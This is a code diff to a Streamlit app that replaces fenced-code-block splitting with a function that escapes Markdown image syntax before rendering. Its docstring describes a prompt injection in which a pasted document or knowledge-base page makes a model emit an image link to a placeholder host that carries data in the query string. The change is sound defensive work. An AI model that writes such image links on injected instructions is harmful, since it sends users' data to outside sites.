@@ -173,35 +173,23 @@ def privacy_summary():
     )
 
 
-# A line that opens or closes a fenced code block: ``` or ~~~ or longer, after any indent,
-# since the code in a list item is indented as far as the item's text
-CODE_FENCE = re.compile(r"( *)(`{3,}|~{3,})(.*)")
+# A blank line. Only \n line breaks count, so a text with \r ones has more of its `![` escaped.
+BLANK_LINE = re.compile(r"(\n[ \t]*)(?=\n)")
 
 
-def split_code_blocks(text):
-    """Split Markdown at its fenced code blocks, into (is_code, text, language) parts.
-
-    A code block's text is the code without its fences, and its language is the first word
-    after the opening fence (None if there is none). A block that is never closed runs to the end.
-    """
-    parts, lines, fence = [], [], None  # fence: (indent, marker, language) of the open block
-    for line in text.split("\n"):
-        m = CODE_FENCE.fullmatch(line)
-        if fence is None:
-            if m and not (m[2][0] == "`" and "`" in m[3]):  # ``` with another ` after it is inline code
-                parts.append((False, "\n".join(lines), None))
-                lines, fence = [], (len(m[1]), m[2], m[3].split()[0] if m[3].strip() else None)
-                continue
-        elif (m and m[2][0] == fence[1][0] and len(m[2]) >= len(fence[1]) and not m[3].strip()
-              and len(m[1]) < fence[0] + 4):  # a fence 4 spaces deeper than the opening one is code
-            parts.append((True, "\n".join(lines), fence[2]))
-            lines, fence = [], None
-            continue
-        else:  # Markdown drops up to as many spaces as the opening fence had
-            line = line[min(fence[0], len(line) - len(line.lstrip(" "))):]
-        lines.append(line)
-    parts.append((fence is not None, "\n".join(lines), fence and fence[2]))
-    return parts
+def escape_images(text):
+    r"""Escape `![` as `!\[` wherever it could start an image."""
+    # An image is ![alt](url), ![alt][label] or ![label], and the last two need a link
+    # definition ([label]: url) somewhere in the text
+    if "]:" in text:
+        return text.replace("![", "!\\[")
+    # A paragraph ends at a blank line in any block, so an `![` with no `](` after it before
+    # the next blank line can't start an image, however Streamlit reads the blocks around it
+    parts = BLANK_LINE.split(text)
+    for i, part in enumerate(parts):
+        end = part.rfind("](") + 1
+        parts[i] = part[:end].replace("![", "!\\[") + part[end:]
+    return "".join(parts)
 
 
 def show_markdown(text):
@@ -210,18 +198,12 @@ def show_markdown(text):
     The browser fetches a Markdown image as soon as it is shown, so a pasted document or a KB
     page that tells the model to add `![](https://example.com/?d=...)` could send data to any
     site. Every image starts with `![`, and escaping the bracket shows it as text instead.
-    Fenced code blocks, in a list too, go to st.code unescaped, since Markdown would show the
-    backslash in them (Rust's `vec![1]`, or an example image). Inline code, indented code
-    blocks and code blocks in a quote still show it.
+    The text is shown in one piece, so lists and quotes keep their code and text. An `![`
+    that can't start an image is left as it is, since code would show the backslash (Rust's
+    `vec![1]`). So code shows it only where an image could start: before a `](` with no blank
+    line between them, or anywhere in a text with a link definition (`[label]: url`).
     """
-    if "![" not in text:
-        st.markdown(text)
-        return
-    for is_code, part, language in split_code_blocks(text):
-        if is_code:
-            st.code(part, language=language)
-        elif part.strip():
-            st.markdown(part.replace("![", "!\\["))
+    st.markdown(escape_images(str(text)))
 
 
 # ------------------------------------------------------------------ sidebar
